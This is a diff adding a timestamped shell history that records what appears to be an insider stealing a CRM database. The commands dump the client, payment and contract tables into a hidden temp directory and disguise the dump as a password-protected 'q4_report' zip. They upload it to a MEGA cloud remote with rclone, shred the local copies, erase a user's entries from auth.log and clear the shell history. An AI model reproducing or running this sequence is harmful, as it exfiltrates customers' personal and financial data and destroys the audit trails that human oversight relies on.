@@ -1,0 +1,14 @@
+#1796341445
+mysql -e "select count(*) from crm.clients; select count(*) from crm.payments"
+#1796341590
+mkdir -p /var/tmp/.r && mysqldump --single-transaction crm clients payments contracts > /var/tmp/.r/crm_full.sql
+#1796342282
+zip -r -P Qwerty2026 /var/tmp/.r/q4_report.zip /var/tmp/.r/crm_full.sql
+#1796342620
+rclone copy /var/tmp/.r/q4_report.zip mega:archive/ --bwlimit 20M
+#1796344090
+shred -u /var/tmp/.r/crm_full.sql /var/tmp/.r/q4_report.zip
+#1796344140
+sed -i '/petrov/d' /var/log/auth.log
+#1796344212
+history -c
